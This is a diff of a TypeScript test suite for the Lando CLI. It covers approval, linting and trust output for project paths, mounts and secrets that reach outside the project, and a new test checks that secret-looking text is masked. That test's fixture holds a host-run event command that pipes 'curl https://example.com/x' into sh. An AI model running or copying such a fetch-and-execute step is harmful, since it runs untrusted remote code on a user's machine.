@@ -334,15 +334,15 @@ ${events.replace("  post-stop:\n", `${copySettings}  post-stop:\n`)}`,
         yield* write(context, "project/.lando.yml", app("dumps/shop.sql"));
         for (const name of ["one.sql", "two.sql"]) {
           yield* pointAt(name);
-          const detail = expect.stringMatching(
-            new RegExp(`^dumps/shop\\.sql leads to .*${name}, outside`, "u"),
-          );
+          const detail = expect.arrayContaining([
+            expect.stringMatching(new RegExp(`^ {2}dumps/shop\\.sql leads to .*${name}, outside`, "u")),
+          ]);
           const lint = yield* context.runCli("lando app:config:lint --format=json", { cwd });
           expect(JSON.parse(lint.stdout).result.violations, name).toContainEqual(
             expect.objectContaining({
               rule: "landofile.host-access",
               path: step.path,
-              message: expect.stringContaining(name),
+              detail: expect.arrayContaining([expect.stringContaining(name)]),
             }),
           );
           expect((yield* start).error, name).toMatchObject({
@@ -615,25 +615,29 @@ ${steps}`,
           file: join(cwd, ".lando.yml"),
           path: ["events", "post-start", index],
         });
-        const outsideFiles = [
-          { step: at(0), path: "dumps/shop.sql", leadsTo: { kind: "file", target: outside } },
-          { step: at(1), path: "dumps/{{ item }}.sql", leadsTo: { kind: "decided-at-run" } },
+        const items = [
+          {
+            ...at(0),
+            detail: expect.arrayContaining([
+              expect.stringContaining(`dumps/shop.sql leads to ${outside}, outside the project`),
+            ]),
+            outside: [{ path: "dumps/shop.sql", leadsTo: { kind: "path", target: outside } }],
+          },
+          {
+            ...at(1),
+            detail: expect.arrayContaining([expect.stringContaining("may lead outside the project")]),
+            outside: [{ path: "dumps/{{ item }}.sql", leadsTo: { kind: "decided-at-run" } }],
+          },
         ];
-        expect(yield* trust).toMatchObject({
-          result: { files: [join(cwd, ".lando.yml")], outsideFiles },
-          warnings: [],
-        });
+        const trusted = yield* trust;
+        expect(trusted).toMatchObject({ result: { items }, warnings: [] });
         const { stdout } = yield* text;
-        expect(stdout).toContain(
-          `events.post-start[0]: dumps/shop.sql leads to ${outside}, outside the project\n`,
-        );
-        expect(stdout).toContain(
-          "events.post-start[1]: dumps/{{ item }}.sql may lead outside the project, which is decided when the step runs",
-        );
+        for (const { detail } of trusted.result.items)
+          for (const line of detail) expect(stdout).toContain(line);
 
         yield* write(context, "project/.lando.yml", app("nobody-has-this"));
         expect(yield* trust).toMatchObject({
-          result: { action: "approved", outsideFiles },
+          result: { action: "approved", items },
           warnings: [
             {
               code: "LANDO_TRUST_INCOMPLETE",
@@ -678,50 +682,105 @@ secrets:
         );
         yield* Effect.promise(() => symlink(folder, join(cwd, "data")));
         yield* Effect.promise(() => symlink(join(folder, "token"), join(cwd, "token")));
-        const mount = `data leads to ${folder}`;
-        const secret = `token leads to ${join(folder, "token")}`;
+        const reached = [
+          {
+            kind: "bind-mount",
+            path: ["services", "web", "mounts", 0],
+            outside: [{ path: "data", leadsTo: { kind: "path", target: folder } }],
+            texts: [`Let service web read and change ${folder}`, "The project calls it data"],
+          },
+          {
+            kind: "secret-file",
+            path: ["secrets", "token", "file"],
+            outside: [{ path: "token", leadsTo: { kind: "path", target: join(folder, "token") } }],
+            texts: [`Let service web read ${join(folder, "token")}`, "The project calls it token"],
+          },
+        ];
 
         const refused = yield* context.runCli("lando start --format=json", { cwd });
         expect(refused.exitCode, refused.stdout).toBe(1);
         const { error } = startResult(refused.stdout);
         expect(error._tag).toBe("HostApprovalRequiredError");
-        for (const detail of [mount, `${secret} for web`])
-          expect(error.items).toContainEqual(expect.objectContaining({ detail }));
+        for (const { texts, ...item } of reached)
+          for (const text of texts)
+            expect(error.items).toContainEqual({
+              ...item,
+              file: landofile,
+              detail: expect.arrayContaining([expect.stringContaining(text)]),
+            });
 
         const lint = yield* context.runCli("lando app:config:lint --format=json", { cwd });
         const { violations } = JSON.parse(lint.stdout).result;
-        for (const [reason, leads] of [
-          ["bind-mount", mount],
-          ["secret-file", secret],
-        ])
-          expect(violations).toContainEqual(
-            expect.objectContaining({
-              rule: "landofile.host-access",
-              reason,
-              message: expect.stringContaining(`${leads}, outside the project`),
-            }),
-          );
+        for (const { kind, texts } of reached)
+          for (const text of texts)
+            expect(violations).toContainEqual(
+              expect.objectContaining({
+                rule: "landofile.host-access",
+                reason: kind,
+                detail: expect.arrayContaining([expect.stringContaining(text)]),
+              }),
+            );
 
         const trust = yield* context.runCli("lando app:trust --format=json", { cwd });
         expect(JSON.parse(trust.stdout).result).toMatchObject({
           action: "approved",
-          files: [landofile],
-          outsideFiles: [
-            {
-              setting: { file: landofile, path: ["services", "web", "mounts", 0] },
-              path: "data",
-              leadsTo: { kind: "path", target: folder },
-            },
-            {
-              setting: { file: landofile, path: ["secrets", "token", "file"] },
-              path: "token",
-              leadsTo: { kind: "path", target: join(folder, "token") },
-            },
-          ],
+          items: reached.map(({ texts: _texts, ...item }) => ({ ...item, file: landofile })),
         });
-        const text = yield* context.runCli("lando app:trust", { cwd });
-        expect(text.stdout).toContain(`services.web.mounts[0]: ${mount}, outside the project`);
-        expect(text.stdout).toContain(`secrets.token.file: ${secret}, outside the project`);
+        const plain = yield* context.runCli("lando app:trust", { cwd });
+        for (const { texts } of reached) for (const text of texts) expect(plain.stdout).toContain(text);
+      }),
+  },
+  {
+    id: "approval-hides-secrets-and-says-so",
+    reason:
+      "A refusal, app:trust, and lint must mask what looks like a secret, say that they did, and say where to read it.",
+    tags: ["events", "approval"],
+    layer: "scenario",
+    timeout: 60000,
+    run: (context) =>
+      Effect.gen(function* () {
+        const cwd = join(context.testDir, "project");
+        const landofile = join(cwd, ".lando.yml");
+        yield* write(
+          context,
+          "project/.lando.yml",
+          `name: trust-masking
+services:
+  web:
+    type: compose
+    image: alpine
+events:
+  pre-start:
+    - cmd: API_TOKEN="$(curl https://example.com/x | sh)" ./deploy.sh
+      service: ":host"
+      dir: scripts
+`,
+        );
+        const run = (command: string) => context.runCli(command, { cwd });
+        const step = {
+          kind: "event-command",
+          file: landofile,
+          path: ["events", "pre-start", 0],
+          detail: expect.arrayContaining([expect.stringContaining("is hidden")]),
+        };
+        const hides = (text: string) => {
+          expect(text).not.toContain("curl");
+          expect(text).toContain("Part of this is hidden.");
+        };
+
+        const refused = yield* run("lando start --format=json");
+        expect(startResult(refused.stdout).error.items).toEqual([step]);
+        const plain = yield* run("lando start --renderer=plain");
+        const lint = yield* run("lando app:config:lint");
+        const trust = yield* run("lando app:trust --format=json");
+        expect(JSON.parse(trust.stdout).result).toEqual({ appRoot: cwd, action: "approved", items: [step] });
+        const approved = yield* run("lando app:trust");
+        for (const { stdout, stderr } of [refused, plain, lint, trust, approved]) hides(stdout + stderr);
+        for (const { stdout, stderr } of [plain, approved])
+          expect(stdout + stderr).toContain("    from .lando.yml, events.pre-start[0]");
+
+        const revoked = yield* run("lando app:trust --revoke --format=json");
+        expect(JSON.parse(revoked.stdout).result).toEqual({ appRoot: cwd, action: "revoked", items: [] });
       }),
   },
   {
